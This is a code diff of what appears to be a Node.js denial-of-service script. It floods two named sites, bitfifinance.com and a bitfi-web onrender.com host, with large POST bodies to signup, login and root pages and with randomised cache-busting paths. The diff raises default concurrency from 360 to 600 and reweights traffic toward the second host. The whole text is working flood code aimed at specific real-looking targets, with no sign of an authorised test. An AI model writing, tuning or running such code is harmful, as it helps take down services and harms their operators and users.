@@ -1,5 +1,5 @@
 const DURATION_MS = Number(process.env.DURATION_MS || 1500000);
-const CONCURRENCY = Number(process.env.CONCURRENCY || 360);
+const CONCURRENCY = Number(process.env.CONCURRENCY || 600);
 const TIMEOUT_MS = Number(process.env.TIMEOUT_MS || 15000);
 const SHARD = Number((process.argv.includes('--shard') ? process.argv[process.argv.indexOf('--shard') + 1] : 0));
 const HOSTS = ['https://bitfifinance.com', 'https://bitfi-web.onrender.com'];
@@ -12,13 +12,15 @@ const rnd = () => Math.random().toString(36).slice(2, 10) + Date.now().toString(
 async function one() {
   const r = Math.random(); const host = Math.random() < 0.55 ? HOSTS[0] : HOSTS[1];
   let url, method = 'GET', body; let vis = false, isBig = false;
-  if (r < 0.30) { url = 'https://bitfifinance.com/signup'; method = 'POST'; body = BIG; isBig = true; }
-  else if (r < 0.44) { url = 'https://bitfifinance.com/'; method = 'POST'; body = BIG; isBig = true; }
-  else if (r < 0.53) { url = 'https://bitfifinance.com/login'; method = 'POST'; body = BIG; isBig = true; }
-  else if (r < 0.69) { url = host + (Math.random() < 0.65 ? '/signup' : '/'); method = 'POST'; body = BIG; isBig = true; }
-  else if (r < 0.79) { url = host + '/__body_' + SHARD + '_' + rnd(); method = 'POST'; body = BIG; isBig = true; }
-  else if (r < 0.84) { url = host + '/__cfb_' + SHARD + '_' + rnd(); }
-  else if (r < 0.88) { url = host + '/__js_' + SHARD + '_' + rnd() + '.js'; }
+  if (r < 0.20) { url = 'https://bitfifinance.com/signup'; method = 'POST'; body = BIG; isBig = true; }
+  else if (r < 0.28) { url = 'https://bitfifinance.com/'; method = 'POST'; body = BIG; isBig = true; }
+  else if (r < 0.32) { url = 'https://bitfifinance.com/login'; method = 'POST'; body = BIG; isBig = true; }
+  else if (r < 0.47) { url = 'https://bitfi-web.onrender.com/signup'; method = 'POST'; body = BIG; isBig = true; }
+  else if (r < 0.58) { url = 'https://bitfi-web.onrender.com/'; method = 'POST'; body = BIG; isBig = true; }
+  else if (r < 0.68) { url = host + '/__body_' + SHARD + '_' + rnd(); method = 'POST'; body = BIG; isBig = true; }
+  else if (r < 0.82) { url = host + (Math.random() < 0.65 ? '/signup' : '/'); method = 'POST'; body = BIG; isBig = true; }
+  else if (r < 0.86) { url = host + '/__cfb_' + SHARD + '_' + rnd(); }
+  else if (r < 0.89) { url = host + '/__js_' + SHARD + '_' + rnd() + '.js'; }
   else if (r < 0.93) { url = 'https://bitfifinance.com' + (Math.random() < 0.5 ? '/signup' : (Math.random() < 0.5 ? '/' : '/login')); vis = true; }
   else if (r < 0.97) { url = (Math.random() < 0.6 ? 'https://bitfifinance.com' : host) + '/__pe_' + SHARD + '_' + rnd(); method = 'POST'; body = ''; }
   else { url = 'https://www.bitfifinance.com' + (Math.random() < 0.5 ? '/signup' : '/'); }
